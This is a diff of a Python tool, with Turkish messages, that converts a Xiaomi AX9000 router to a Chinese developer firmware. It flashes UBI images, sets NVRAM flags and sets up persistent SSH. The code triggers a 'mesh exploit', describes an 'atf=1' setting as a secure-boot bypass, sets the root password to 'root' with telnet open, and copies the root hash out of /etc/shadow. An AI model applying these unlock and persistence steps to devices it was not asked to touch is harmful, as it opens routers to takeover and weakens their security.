-    print(c_yellow(f"\n>>> DIKKAT: {target_mtd} FORMATLANIYOR VE CIN DEV 1.0.140 YAZILIYOR... <<<"))
-    print(c_cyan("[-] Bu islem yaklasik 30-45 saniye surecektir, lutfen bekleyin..."))
-    
-    flash_cmd = f"ubiformat /dev/{target_mtd} -y -f /tmp/root_1.0.140.ubi; echo 'UBI_EXIT_STATUS='$?"
-    flash_res = tn.exec_cmd(flash_cmd, timeout=180)
-
-    exit_match = re.search(r'UBI_EXIT_STATUS=(\d+)', flash_res)
-    exit_code = int(exit_match.group(1)) if exit_match else -1
-
-    if exit_code != 0 or "error" in flash_res.lower() or "flashing eraseblock" not in flash_res.lower():
-        print(c_red(f"\n[KRITIK HATA] Ubiformat yazma islemi BASARISIZ oldu! (Exit code: {exit_code})"))
-        print(c_red(f"Modem Konsol Ciktisi:\n{flash_res.strip()[-300:]}"))
-        print(c_yellow("\n[GUVENLIK KORUMASI] Yuva degistirme islemi TAMAMEN IPTAL EDILDI."))
-        print(c_yellow("Modeminizin calisan aktif sistemi korunmustur. Cihazi yeniden baslatirsaniz mevcut surum acilacaktir."))
-        tn.exec_cmd("rm -f /tmp/root_1.0.140.ubi")
-        tn.close()
-        return False
-
-    print(c_green(f"[+] Ubiformat yazma tamamlandi (Exit code: {exit_code})."))
-
-    # DONANIM GERİ OKUMA VE DOĞRULAMA (HARDWARE READ-BACK VERIFICATION)
-    mtd_num = target_mtd.replace("mtd", "")
-    print(c_cyan(f"[-] Yazilan {target_mtd} yuvasi UBI baglantisi kurularak dogrulaniyor (ubiattach)..."))
-    
-    tn.exec_cmd(f"ubidetach -m {mtd_num} 2>/dev/null", timeout=5)
-    attach_res = tn.exec_cmd(f"ubiattach -m {mtd_num} -d 2 2>&1", timeout=15)
-    ubinfo_res = tn.exec_cmd("ubinfo /dev/ubi2 2>&1", timeout=10)
-    tn.exec_cmd(f"ubidetach -m {mtd_num} 2>/dev/null", timeout=10)
-
-    vol_match = re.search(r'Volumes count:\s*(\d+)', ubinfo_res)
-    vol_count = int(vol_match.group(1)) if vol_match else 0
-
-    if vol_count < 2 or "ubi2" not in ubinfo_res or "kernel" not in ubinfo_res or "ubi_rootfs" not in ubinfo_res:
-        print(c_red(f"\n[KRITIK HATA] Yazilan {target_mtd} UBI dosya sistemi dogrulamasindan gecemedi!"))
-        print(c_red(f"HATA: Beklenen 'kernel' ve 'ubi_rootfs' bolumleri UBI icinde tespit edilemedi (Volume sayisi: {vol_count})!"))
-        print(c_red(f"ubiattach / ubinfo ciktisi:\n{attach_res}\n{ubinfo_res}"))
-        print(c_yellow("\n[GUVENLIK KORUMASI] Yuva degistirme IPTAL EDILDI. Aktif calisan yuvaniz korunuyor."))
-        tn.exec_cmd("rm -f /tmp/root_1.0.140.ubi")
-        tn.close()
-        return False
-
-    print(c_green(f"[+] {target_mtd} UBI dosya sistemi (NAND kernel + ubi_rootfs, {vol_count} Volume) dogrulandi!"))
-
-    # Configure ATF=1 and NVRAM variables
-    print(c_cyan("[6/7] Qualcomm Secure Boot baypasi (atf=1) ve Cin NVRAM parametreleri yaziliyor..."))
-    nvram_cmds = [
-        "nvram set atf=1",
-        "nvram set boot_wait=on",
-        "nvram set bootdelay=3",
-        "nvram set uart_en=1",
-        "nvram set telnet_en=1",
-        "nvram set ssh_en=1",
-        "nvram set CountryCode=CN",
-        f"nvram set flag_boot_rootfs={target_slot}",
-        f"nvram set flag_last_success={target_slot}",
-        "nvram set flag_boot_success=1",
-        "nvram set flag_try_sys1_failed=0",
-        "nvram set flag_try_sys2_failed=0",
-        "nvram set flag_format_overlay=1",
-        "nvram commit",
-        "bdata set CountryCode=CN 2>/dev/null || true",
-        "bdata set telnet_en=1 2>/dev/null || true",
-        "bdata set ssh_en=1 2>/dev/null || true",
-        "bdata set uart_en=1 2>/dev/null || true",
-        "bdata set boot_wait=on 2>/dev/null || true",
-        "bdata commit 2>/dev/null || true",
-        "rm -f /tmp/root_1.0.140.ubi",
-        "sync; sync"
-    ]
-    for nc in nvram_cmds:
-        tn.exec_cmd(nc, timeout=5)
-
-    verify = tn.exec_cmd(f"nvram get flag_boot_rootfs; nvram get atf; nvram get CountryCode", timeout=5)
-    print(c_green(f"[+] NVRAM Dogrulama: {verify.strip().replace(chr(10), ' | ')}"))
-
-    print(c_cyan("\n[7/7] Modem yeniden baslatiliyor ve acilis dogrulaniyor..."))
-    tn.write("reboot\r\n")
-    time.sleep(1)
-    tn.close()
-
-    print(c_yellow("[-] Modem yeniden baslatildi. Acilis yaklasik 2-3 dakika surecektir."))
-    print(c_yellow("[-] Isiklar maviye donene kadar modeme dokunmayin.\n"))
-
-    reboot_success = False
-    verified_rom = "Bilinmiyor"
-    start_wait = time.time()
-    time.sleep(25)  # initial wait for router to go down
-
-    while time.time() - start_wait < 240:
-        elapsed = int(time.time() - start_wait)
-        sys.stdout.write(f"\r[-] Modem acilisi ve servisler bekleniyor ({elapsed} sn gecti)... ")
-        sys.stdout.flush()
-        time.sleep(4)
-        try:
-            r = requests.get(f"http://{ip}/cgi-bin/luci/web", timeout=3)
+            r = requests.get(f"http://{self.ip}/cgi-bin/luci/api/xqsystem/init_info", timeout=timeout)
             if r.status_code == 200:
-                rom_m = re.search(r"romVersion:\s*'([^']+)'", r.text)
-                if rom_m:
-                    verified_rom = rom_m.group(1).strip()
-                reboot_success = True
-                break
+                data = r.json()
+                if isinstance(data, dict) and (data.get("hardware") or data.get("romversion")):
+                    self.info["hardware"] = str(data.get("hardware", "Bilinmiyor")).upper()
+                    self.info["rom_version"] = str(data.get("romversion", "Bilinmiyor")).strip()
+                    self.info["countrycode"] = str(data.get("countrycode", "Bilinmiyor")).strip()
+                    self.info["language"] = str(data.get("language", "Bilinmiyor")).strip()
+                    self.info["inited"] = data.get("inited")
+                    self.info["serial"] = str(data.get("id", "")).strip()
+                    return True
         except Exception:
             pass
 
-    print()
-    if reboot_success and "1.0.140" in verified_rom:
-        print(c_bold(c_green("\n" + "="*68)))
-        print(c_bold(c_green("  TEBRIKLER! MODEM ACILDI VE YENI SURUM BASARIYLA DOGRULANDI!")))
-        print(c_bold(c_green("="*68)))
-        print(c_green(f"[+] Dogrulanan Aktif Surum : {verified_rom} (Cin Gelistirici)"))
-        print(c_green(f"[+] Acilan Yuva           : {slot_name}"))
-        print(c_green(f"[+] Web Yonetim Adresi    : http://{ip}"))
-        print(c_yellow("""
-- Modeminiz artik resmi Cin Gelistirici (1.0.140 Dev) surumuyle calisiyor!
-- Tarayicinizdan 192.168.31.1 adresine giderek ilk Wi-Fi kurulumunu yapabilirsiniz.
-- Kalici SSH kurmak icin ana menuden [2] secenegini calistirabilirsiniz.
-"""))
-    elif reboot_success:
-        print(c_bold(c_red("\n" + "="*68)))
-        print(c_bold(c_red("  UYARI: MODEM HEDEF SURUMLE ACILMADI!")))
-        print(c_bold(c_red("="*68)))
-        print(c_yellow(f"[!] Tespit Edilen Surum : {verified_rom} (Beklenen: 1.0.140)"))
-        print(c_yellow("Modem yeni surum yerine eski yedek sistemden baslatilmis olabilir."))
-        print(c_yellow("Lutfen baglantilari kontrol edip araci tekrar calistirin."))
-    else:
-        print(c_yellow("\n[!] Modem yaniti henuz alinamadi. On LED'ler maviye donene kadar bekleyin."))
-        print(c_yellow(f"    LED'ler maviye donunce tarayicinizdan http://{ip} adresine ulasabilirsiniz."))
-
-    return True
-
-# --- KALICI ROOT / SSH AYARLAMA ---
-def do_setup_ssh(ip, web_pass):
-    print("\n" + "="*68)
-    print(c_bold("       KALICI ROOT SSH & DROPBEAR AKTIVASYONU (PORT 22)"))
-    print("="*68)
-    gw = XiaomiGateway(ip, web_pass)
-    if not gw.detect():
-        print(c_red(f"[HATA] {ip} adresindeki modeme ulasilamadi."))
-        return False
-
-    ok, msg = gw.login()
-    if not ok:
-        print(c_red(f"[HATA] Web arayuzune giris yapilamadi: {msg}"))
-        return False
-    print(c_green(f"[+] Web arayuzune giris basarili!"))
-
-    print(c_cyan("[-] Mesh exploit tetikleniyor..."))
-    gw.trigger_mesh_exploit()
-    gw.unlock_telnet_ssh("root")
-    print(c_green("[+] Root sifresi 'root' olarak ayarlandi, Dropbear SSH (Port 22) ve Telnet (Port 23) baslatildi!"))
-
-    # Permanent patch
-    try:
-        tn = SimpleTelnet(ip, 23, timeout=5)
-        tn.read_until(b"login: ", timeout=3)
-        tn.write("root\r\n")
-        tn.read_until(b"Password: ", timeout=3)
-        tn.write("root\r\n")
-        tn.read_until(b"# ", timeout=4)
-        patch_cmd = (
-            "mkdir -p /etc/crontabs/patches && "
-            "cat << 'EOF' > /etc/crontabs/patches/ssh_patch.sh\n"
-            "#!/bin/sh\n"
-            "nvram set ssh_en=1\n"
-            "nvram set telnet_en=1\n"
-            "nvram commit\n"
-            "if grep -q '= \"release\"' /etc/init.d/dropbear ; then\n"
-            "    sed -i 's/= \"release\"/= \"XXXXXX\"/g' /etc/init.d/dropbear\n"
-            "fi\n"
-            "/etc/init.d/dropbear enable\n"
-            "/etc/init.d/dropbear start 2>/dev/null\n"
-            "EOF\n"
-            "chmod +x /etc/crontabs/patches/ssh_patch.sh && "
-            "/etc/crontabs/patches/ssh_patch.sh && "
-            "grep -q 'ssh_patch.sh' /etc/crontabs/root 2>/dev/null || echo '*/1 * * * * /etc/crontabs/patches/ssh_patch.sh >/dev/null 2>&1' >> /etc/crontabs/root"
-        )
-        tn.exec_cmd(patch_cmd, timeout=10)
-        tn.close()
-        print(c_green("[+] Kalici SSH Cron yamasi (/etc/crontabs/patches/ssh_patch.sh) kuruldu!"))
-        print(c_green("[+] Artik modem her yeniden basladiginda SSH otomatik acik kalacaktir."))
-    except Exception as e:
-        print(c_yellow(f"[!] Telnet otomatik yama uyarisi: {e}"))
-    return True
-
-# --- SAF CN + MI HOME & BDATA DONANIM BOLGESI GUNCELLEME (v2.0) ---
-def _connect_telnet_session(ip, web_pass="", root_pass="root"):
-    if not test_port(ip, 23):
-        if not web_pass:
-            return None, "Telnet (23) kapali. Once [2] ile SSH/Telnet acin veya web sifresini girin."
-        gw = XiaomiGateway(ip, web_pass)
-        if not gw.detect():
-            return None, f"{ip} adresindeki modeme ulasilamadi."
-        ok, msg = gw.login()
-        if not ok:
-            return None, f"Web arayuzune giris yapilamadi: {msg}"
-        gw.trigger_mesh_exploit()
-        gw.unlock_telnet_ssh(root_pass or "root")
-        time.sleep(2)
-
-    pwd_to_try = root_pass if root_pass else "root"
-    for _ in range(5):
+        # 2. Yedek kaynak: /cgi-bin/luci/web HTML sayfasi
         try:
-            tn = SimpleTelnet(ip, 23, timeout=4)
-            data = tn.read_until(b"login: ", timeout=3)
-            if b"login: " in data:
-                tn.write("root\r\n")
-                pdata = tn.read_until(b"Password: ", timeout=3)
-                if b"Password: " in pdata:
-                    tn.write(pwd_to_try + "\r\n")
-            prompt = tn.read_until(b"# ", timeout=4)
-            if b"Login incorrect" in prompt:
-                tn.close()
-                return None, "Telnet root sifresi hatali! Ozel root sifrenizi degistirdiyseniz onu girin."
-            if b"# " in prompt or b"root@" in prompt:
-                return tn, None
-            tn.close()
+            r = requests.get(f"http://{self.ip}/cgi-bin/luci/web", timeout=timeout)
+            if r.status_code == 200:
+                page = r.text
+                hw = re.findall(r"hardware\s*=\s*'([^']+)'", page) or re.findall(r"hardwareVersion:\s*'([^']+)'", page)
+                rom = re.search(r"romVersion:\s*'([^']+)'", page)
+                self.info["hardware"] = hw[0].upper() if hw else "Bilinmiyor"
+                self.info["rom_version"] = rom.group(1).strip() if rom else "Bilinmiyor"
+                return True
         except Exception:
-            time.sleep(1)
-    return None, "Telnet konsoluna baglanilamadi!"
+            pass
+        return False
 
-def _verify_ra70_model(tn):
-    model_raw = tn.exec_cmd("cat /proc/xiaoqiang/model 2>/dev/null || nvram get model", timeout=5)
-    model_lines = [l.strip() for l in model_raw.splitlines() if l.strip() and not l.startswith('#') and 'cat ' not in l and 'nvram ' not in l]
+
+# --- Yalnizca Yerel LAN Arayuzune Bagli Tek-Dosya HTTP Sunucusu ---
+class ReusableTCPServer(socketserver.TCPServer):
+    allow_reuse_address = True
+
+
+class SingleFileServer:
+    def __init__(self, file_path, bind_ip="127.0.0.1", port=8998):
+        self.file_path = file_path
+        self.bind_ip = bind_ip
+        self.port = port
+        self.httpd = None
+        self.thread = None
+
+    def start(self):
+        file_path = self.file_path
+
+        class Handler(http.server.BaseHTTPRequestHandler):
+            def do_GET(self_inner):
+                if self_inner.path == "/root_1.0.140.ubi":
+                    try:
+                        size = os.path.getsize(file_path)
+                        self_inner.send_response(200)
+                        self_inner.send_header("Content-Type", "application/octet-stream")
+                        self_inner.send_header("Content-Length", str(size))
+                        self_inner.end_headers()
+                        with open(file_path, "rb") as f:
+                            while True:
+                                chunk = f.read(65536)
+                                if not chunk:
+                                    break
+                                self_inner.wfile.write(chunk)
+                    except Exception:
+                        self_inner.send_error(500)
+                else:
+                    self_inner.send_error(404)
+
+            def log_message(self_inner, fmt, *args):
+                pass
+
+        self.httpd = ReusableTCPServer((self.bind_ip, self.port), Handler)
+        self.port = self.httpd.server_address[1]
+        self.thread = threading.Thread(target=self.httpd.serve_forever, daemon=True)
+        self.thread.start()
+
+    def stop(self):
+        if self.httpd:
+            try:
+                self.httpd.shutdown()
+                self.httpd.server_close()
+            except Exception:
+                pass
+            self.httpd = None
+
+
+def get_local_lan_ip(target_ip="192.168.31.1"):
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.connect((target_ip, 80))
+        ip = s.getsockname()[0]
+        s.close()
+        return ip
+    except Exception:
+        return "192.168.31.2"
+
+
+def verify_ra70_model(ssh):
+    model_raw, _ = ssh.exec_cmd(
+        "if [ -r /proc/xiaoqiang/model ]; then cat /proc/xiaoqiang/model; echo ''; else nvram get model; fi",
+        timeout=5,
+    )
+    model_lines = [line.strip() for line in model_raw.splitlines() if line.strip()]
     model_val = model_lines[0] if model_lines else ""
-    if not re.search(r'^\s*RA70\s*$', model_val, re.IGNORECASE):
+    if not re.search(r"^\s*RA70\s*$", model_val, re.IGNORECASE):
         return False, model_val
     return True, model_val.upper()
 
-def _print_mihome_tips():
-    print("\n" + "-"*68)
+
+def router_file_sha256(ssh, remote_path):
+    q = sh_quote(remote_path)
+    out, rc = ssh.exec_cmd(
+        f"if command -v sha256sum >/dev/null 2>&1; then sha256sum {q}; else openssl dgst -sha256 {q}; fi",
+        timeout=30,
+    )
+    if rc != 0:
+        return None
+    return extract_sha256_from_output(out)
+
+
+def download_router_file_verified(ssh, remote_path, local_path):
+    """
+    Router'daki kucuk ikili yedek dosyasini (bdata) base64 ile SSH uzerinden PC'ye indirir
+    ve PC <-> Modem birebir SHA-256 eslesmesini dogrular.
+    """
+    remote_sha = router_file_sha256(ssh, remote_path)
+    if not remote_sha:
+        return False, f"Modemdeki {remote_path} dosyasinin SHA-256 degeri hesaplanamadi."
+
+    b64_out, rc = ssh.exec_cmd(
+        f"if command -v base64 >/dev/null 2>&1; then base64 {sh_quote(remote_path)}; "
+        f"else openssl base64 -A -in {sh_quote(remote_path)}; fi",
+        timeout=30,
+    )
+    if rc != 0 or not b64_out.strip():
+        return False, f"Modemden {remote_path} okunamadi."
+
+    try:
+        raw_bytes = base64.b64decode("".join(b64_out.split()), validate=True)
+    except Exception as e:
+        return False, f"Base64 cozme hatasi: {e}"
+
+    with open(local_path, "wb") as f:
+        f.write(raw_bytes)
+
+    local_sha = compute_file_sha256(local_path)
+    if local_sha != remote_sha:
+        try:
+            os.remove(local_path)
+        except OSError:
+            pass
+        return False, f"Yedek SHA-256 uyumsuz! (PC: {local_sha} != Modem: {remote_sha})"
+
+    return True, local_sha
+
+
+def get_backup_dir():
+    backup_folder = os.path.join(os.path.dirname(os.path.abspath(sys.argv[0])), "Yedekler")
+    os.makedirs(backup_folder, exist_ok=True)
+    return backup_folder
+
+
+# --- Router Kabuk Betik Olusturuculari (Birim Testlerle Dogrulanir) ---
+def build_ssh_persist_block():
+    """Acilista tek sefer calisan, 0 flash asinmali, Telnet kapatan SSH kalicilik blogu."""
+    return (
+        "# === AX9000 SSH PERSIST START ===\n"
+        "NEED_COMMIT=0\n"
+        "if [ \"$(nvram get ssh_en)\" != \"1\" ]; then nvram set ssh_en=1; NEED_COMMIT=1; fi\n"
+        "if [ \"$(nvram get telnet_en)\" = \"1\" ]; then nvram set telnet_en=0; NEED_COMMIT=1; fi\n"
+        "if [ \"$NEED_COMMIT\" = \"1\" ]; then nvram commit; fi\n"
+        "if grep -q '= \"release\"' /etc/init.d/dropbear 2>/dev/null; then\n"
+        "  sed -i 's/= \"release\"/= \"XXXXXX\"/g' /etc/init.d/dropbear\n"
+        "fi\n"
+        "/etc/init.d/dropbear enable >/dev/null 2>&1 || true\n"
+        "/etc/init.d/dropbear start >/dev/null 2>&1 || true\n"
+        "killall telnetd >/dev/null 2>&1 || true\n"
+        "# === AX9000 SSH PERSIST END ===\n"
+    )
+
+
+def build_ssh_persist_rc_local_cmd():
+    """
+    /etc/rc.local icine idempotent boot-only SSH kaliciligi kurar,
+    eski v1/v2 1 dakikalik ssh_patch.sh cron'unu temizler ve telnetd'yi kapatir.
+    """
+    block = build_ssh_persist_block()
+    return (
+        "if [ -f /etc/crontabs/root ]; then "
+        "sed -i '/ssh_patch\\.sh/d' /etc/crontabs/root; "
+        "rm -f /etc/crontabs/patches/ssh_patch.sh; "
+        "fi; "
+        "touch /etc/rc.local; "
+        "sed -i '/# === AX9000 SSH PERSIST START ===/,/# === AX9000 SSH PERSIST END ===/d' /etc/rc.local; "
+        "cat << 'EOF' > /tmp/ax9000_ssh_persist.sh\n"
+        f"{block}"
+        "EOF\n"
+        "if grep -q '^exit 0' /etc/rc.local; then "
+        "awk 'FNR==NR{b=b $0 \"\\n\"; next} /^exit 0/{printf \"%s\", b} {print}' "
+        "/tmp/ax9000_ssh_persist.sh /etc/rc.local > /tmp/rc.local.new && mv /tmp/rc.local.new /etc/rc.local; "
+        "else cat /tmp/ax9000_ssh_persist.sh >> /etc/rc.local; fi; "
+        "chmod +x /etc/rc.local; sh /tmp/ax9000_ssh_persist.sh; rm -f /tmp/ax9000_ssh_persist.sh"
+    )
+
+
+def build_prepare_clean_etc_cmd(rootfs_vol_id, active_slot, target_slot):
+    """
+    Flash sonrasi iki kritik AX9000 tuzagini ayni anda cozer:
+      1) flag_format_overlay=1 kullanilmadigi icin /data/bdata_backup_original.bin silinmez ve
+         1.0.140'in CHANNEL='release' kilidi yuzunden SSH kapanip kullanici kilitlenmez.
+      2) Yeni yazilan 1.0.140 ubi_rootfs (squashfs) salt-okunur baglanarak tertemiz Cin /etc ve /ini
+         dosyalari /data/etc olarak hazirlanir (eski Global dnsmasq --intercept-ip-address artigi = 0),
+         eski Global /data/etc resmi dual-boot yolu /data/etc_bak (with_os_<active_slot>) altinda saklanir,
+         kullanicinin mevcut root shadow hash'i + yamali dropbear + boot-only rc.local aktarilir!
+    """
+    vol_id = int(rootfs_vol_id)
+    a_slot = int(active_slot)
+    t_slot = int(target_slot)
+    block = build_ssh_persist_block()
+    return (
+        "set -e\n"
+        f"UBI_VOL=/dev/ubi2_{vol_id}\n"
+        f"UBI_BLK=/dev/ubiblock2_{vol_id}\n"
+        "MNT=/tmp/ax9000_new_rootfs\n"
+        "cleanup() {\n"
+        "  umount \"$MNT\" 2>/dev/null || true\n"
+        "  rmdir \"$MNT\" 2>/dev/null || true\n"
+        "  ubiblock --remove \"$UBI_VOL\" 2>/dev/null || true\n"
+        "}\n"
+        "trap 'cleanup; rm -rf /data/etc_new /data/ini_new /tmp/ax9000_rc_blk.sh' EXIT\n"
+        "command -v ubiblock >/dev/null 2>&1\n"
+        "ubiblock --remove \"$UBI_VOL\" 2>/dev/null || true\n"
+        "ubiblock --create \"$UBI_VOL\"\n"
+        "for _i in 1 2 3 4 5; do [ -b \"$UBI_BLK\" ] && break; sleep 1; done\n"
+        "[ -b \"$UBI_BLK\" ]\n"
+        "mkdir -p \"$MNT\"\n"
+        "mount -t squashfs -o ro \"$UBI_BLK\" \"$MNT\"\n"
+        "[ -f \"$MNT/etc/init.d/dropbear\" ] && [ -f \"$MNT/etc/shadow\" ]\n"
+        "rm -rf /data/etc_new /data/ini_new\n"
+        "cp -a \"$MNT/etc\" /data/etc_new\n"
+        "if [ -d \"$MNT/ini\" ]; then cp -a \"$MNT/ini\" /data/ini_new; fi\n"
+        # 1.0.140 CHANNEL='release' dropbear kilidini kaldir
+        "sed -i 's/= \"release\"/= \"XXXXXX\"/g' /data/etc_new/init.d/dropbear\n"
+        "chmod 0755 /data/etc_new/init.d/dropbear\n"
+        # Mevcut yetkili root shadow hash'ini yeni temiz shadow dosyasina aktar
+        "ROOT_SHADOW=$(awk -F: '$1==\"root\"{print; exit}' /etc/shadow 2>/dev/null || true)\n"
+        "if [ -n \"$ROOT_SHADOW\" ]; then\n"
+        "  awk -F: -v r=\"$ROOT_SHADOW\" 'BEGIN{done=0} $1==\"root\"{print r; done=1; next} {print} END{if(!done) print r}' "
+        "/data/etc_new/shadow > /data/etc_new/shadow.tmp && mv /data/etc_new/shadow.tmp /data/etc_new/shadow\n"
+        "  chmod 0600 /data/etc_new/shadow\n"
+        "fi\n"
+        # Mevcut dropbear host anahtarlarini koru (varsa)
+        "if [ -d /etc/dropbear ] && ls /etc/dropbear/dropbear_* >/dev/null 2>&1; then\n"
+        "  mkdir -p /data/etc_new/dropbear\n"
+        "  cp -a /etc/dropbear/dropbear_* /data/etc_new/dropbear/ 2>/dev/null || true\n"
+        "  chmod 0700 /data/etc_new/dropbear\n"
+        "fi\n"
+        # Boot-only SSH kaliciligini yeni rc.local icine yerlestir
+        "touch /data/etc_new/rc.local\n"
+        "cat << 'EOF' > /tmp/ax9000_rc_blk.sh\n"
+        f"{block}"
+        "EOF\n"
+        "if grep -q '^exit 0' /data/etc_new/rc.local; then\n"
+        "  awk 'FNR==NR{b=b $0 \"\\n\"; next} /^exit 0/{printf \"%s\", b} {print}' "
+        "/tmp/ax9000_rc_blk.sh /data/etc_new/rc.local > /data/etc_new/rc.local.new && mv /data/etc_new/rc.local.new /data/etc_new/rc.local\n"
+        "else\n"
+        "  cat /tmp/ax9000_rc_blk.sh >> /data/etc_new/rc.local\n"
+        "fi\n"
+        "chmod +x /data/etc_new/rc.local\n"
+        "rm -f /tmp/ax9000_rc_blk.sh\n"
+        # Resmi Xiaomi dual-boot isaretcisi ve eski Global /data/etc_bak yedegi
+        f"rm -f /data/etc_new/with_os* && touch /data/etc_new/with_os_{t_slot}\n"
+        "cleanup\n"
+        "rm -rf /data/etc_bak\n"
+        "if [ -d /data/etc ]; then\n"
+        "  mv /data/etc /data/etc_bak\n"
+        f"  rm -f /data/etc_bak/with_os* && touch /data/etc_bak/with_os_{a_slot}\n"
+        "fi\n"
+        "mv /data/etc_new /data/etc\n"
+        "if [ -d /data/ini_new ]; then\n"
+        "  rm -rf /data/ini_bak\n"
+        "  [ -d /data/ini ] && mv /data/ini /data/ini_bak || true\n"
+        "  mv /data/ini_new /data/ini\n"
+        "fi\n"
+        "trap - EXIT\n"
+        "sync\n"
+        "echo CLEAN_CN_ETC_READY=1\n"
+    )
+
+
+def build_mi_docker_patch_cmd():
+    """
+    Yalnizca satirin sonundaki ciplak `rm -rf $MI_DOCKER_PATH` (ve tirnakli/suslu varyantlari)
+    hedefler; `rm -rf $MI_DOCKER_PATH/ca-certificates...` gibi alt dosya temizliklerini BOZMAZ.
+    """
+    return (
+        "for f in /usr/sbin/mi_docker_disk_manage.sh /etc/init.d/mi_docker; do "
+        "if [ -f \"$f\" ]; then "
+        "[ -f \"${f}.bak_orig\" ] || cp \"$f\" \"${f}.bak_orig\"; "
+        "sed -i "
+        "-e 's|rm -rf \\$MI_DOCKER_PATH[[:space:]]*$|logger -t ax9000_guard \"Blocked mi_docker wipe\"|g' "
+        "-e 's|rm -rf \"\\$MI_DOCKER_PATH\"[[:space:]]*$|logger -t ax9000_guard \"Blocked mi_docker wipe\"|g' "
+        "-e 's|rm -rf \\${MI_DOCKER_PATH}[[:space:]]*$|logger -t ax9000_guard \"Blocked mi_docker wipe\"|g' "
+        "-e 's|rm -rf \"\\${MI_DOCKER_PATH}\"[[:space:]]*$|logger -t ax9000_guard \"Blocked mi_docker wipe\"|g' "
+        "\"$f\"; "
+        "fi; done; "
+        "uci set mi_docker.settings.enabled='1' 2>/dev/null && uci commit mi_docker 2>/dev/null || true"
+    )
+
+
+def build_docker_firewall_cmd():
+    """
+    /etc/firewall.user icine IPv4 DOCKER-USER WAN DROP ve IPv6 WAN INPUT/FORWARD DROP
+    kurallarini yazar, /etc/config/firewall icine aktif UCI include ekler ve fw3 reload uygular.
+    """
+    return (
+        "WAN_IF=$(uci -q get network.wan.ifname || echo eth4); "
+        "WAN_IF=$(echo $WAN_IF | awk '{print $1}'); "
+        "[ -n \"$WAN_IF\" ] || WAN_IF=eth4; "
+        "touch /etc/firewall.user; "
+        "sed -i '/# AX9000_V2_DOCKER_WAN_SHIELD/d' /etc/firewall.user; "
+        "sed -i '/# AX9000_V2_IPV6_WAN_SHIELD/d' /etc/firewall.user; "
+        "echo \"iptables -L DOCKER-USER >/dev/null 2>&1 && "
+        "(iptables -C DOCKER-USER -i $WAN_IF -m conntrack ! --ctstate RELATED,ESTABLISHED -j DROP 2>/dev/null || "
+        "iptables -I DOCKER-USER 1 -i $WAN_IF -m conntrack ! --ctstate RELATED,ESTABLISHED -j DROP) "
+        "# AX9000_V2_DOCKER_WAN_SHIELD\" >> /etc/firewall.user; "
+        "echo \"command -v ip6tables >/dev/null 2>&1 && ("
+        "ip6tables -C INPUT -i $WAN_IF -m conntrack ! --ctstate RELATED,ESTABLISHED -j DROP 2>/dev/null || "
+        "ip6tables -I INPUT 1 -i $WAN_IF -m conntrack ! --ctstate RELATED,ESTABLISHED -j DROP; "
+        "ip6tables -C FORWARD -i $WAN_IF -m conntrack ! --ctstate RELATED,ESTABLISHED -j DROP 2>/dev/null || "
+        "ip6tables -I FORWARD 1 -i $WAN_IF -m conntrack ! --ctstate RELATED,ESTABLISHED -j DROP) "
+        "# AX9000_V2_IPV6_WAN_SHIELD\" >> /etc/firewall.user; "
+        "if ! grep -q '/etc/firewall.user' /etc/config/firewall 2>/dev/null; then "
+        "uci set firewall.user=include; "
+        "uci set firewall.user.type='script'; "
+        "uci set firewall.user.path='/etc/firewall.user'; "
+        "uci set firewall.user.reload='1'; "
+        "uci set firewall.user.enabled='1'; "
+        "uci commit firewall; "
+        "fi; "
+        "fw3 reload >/dev/null 2>&1 || /etc/init.d/firewall reload >/dev/null 2>&1 || true; "
+        "sh /etc/firewall.user >/dev/null 2>&1 || true; "
+        "echo \"WAN_SHIELD_IF=$WAN_IF\""
+    )
+
+
+def print_mihome_tips():
+    print("\n" + "-" * 70)
     print(c_bold(c_cyan("  XIAOMI HOME (MI HOME) ESLESTIRME VE GUVENLIK IPUCLARI")))
-    print("-"*68)
+    print("-" * 70)
     print("  1. Xiaomi Home uygulamasinda Bolge: " + c_green("Cin Anakarasi (Chinese Mainland)") + " olmali.")
     print("  2. Eslestirme sirasinda telefondaki " + c_yellow("VPN / Tailscale / Ozel DNS") + " gecici kapatilmali.")
     print("  3. AdGuard / Pi-hole kullaniyorsaniz su alan adlarina izin verin:")
     print("     miwifi.com, io.mi.com, sdkconfig.xiaomi.com, statusapi.micloud.xiaomi.net")
     print("  4. " + c_red("ONEMLI:") + " Uygulama 'Sistem guncellemesi var' derse " + c_red("ASLA guncelleme yapmayin!"))
     print("     (1.0.140 Dev surumu SSH + Docker + atf=1 icin en kararli surumdur.)")
-    print("-"*68)
+    print("-" * 70)
 
-def do_pure_cn_conversion(ip, web_pass, root_pass="root"):
-    print("\n" + "="*68)
-    print(c_bold("   SAF CN + XIAOMI HOME DUZELTMESI & KALICI BDATA (EU -> CN)"))
-    print("="*68)
-    print(c_cyan("[-] Modeme baglaniliyor..."))
-    tn, err = _connect_telnet_session(ip, web_pass, root_pass)
-    if not tn:
+
+# --- [1] CIN GELISTIRICI 1.0.140 GECISI (SIFIR KILITLENME, SIFIR BRICK) ---
+def do_flash_process(ip, root_pass):
+    print("\n" + "=" * 70)
+    print(c_bold("       XIAOMI AX9000 -> CIN GELISTIRICI (1.0.140 DEV) GECISI"))
+    print("=" * 70)
+
+    print(c_cyan("[1/7] Imaj dosyasi boyut ve SHA-256 butunlugu dogrulaniyor..."))
+    payload_path, cleanup_path, err = prepare_verified_ubi()
+    if err:
+        print(c_red(f"\n[HATA] {err}"))
+        return False
+    print(c_green(f"[+] Imaj dogrulandi (SHA-256: {EXPECTED_UBI_SHA256})"))
+
+    try:
+        print(c_yellow("\n" + "=" * 70))
+        print(c_bold(c_yellow("  DIKKAT: AYAR SIFIRLAMASI VE ELEKTRIK KESINTISI UYARISI")))
+        print("=" * 70)
+        print(c_yellow("- Gecis sirasinda yeni 1.0.140 icin temiz Wi-Fi/ag ayarlari hazirlanir."))
+        print(c_yellow("- Mevcut root SSH sifreniz korunur; eski Global ayarlar /data/etc_bak'ta saklanir."))
+        print(c_yellow("- Islem sirasinda modemin elektrik ve Ethernet baglantisini kesmeyin."))
+        print(c_yellow("- CountryCode=CN / 30 dBm cikis gucu bazi ulkelerin yasal RF sinirlarini"))
+        print(c_yellow("  asabilir; yerel yonetmeliklere uyum sorumlulugu kullaniciya aittir."))
+        ans = input(c_bold("\nDevam etmek istiyor musunuz? [E/H]: ")).strip().lower()
+        if ans not in ("e", "evet", "y", "yes"):
+            print(c_red("Islem kullanici tarafindan iptal edildi."))
+            return False
+
+        print(c_cyan(f"\n[2/7] {ip}:22 uzerinden sifreli SSH baglantisi kuruluyor..."))
+        ssh, ssh_err = connect_ssh_session(ip, root_pass)
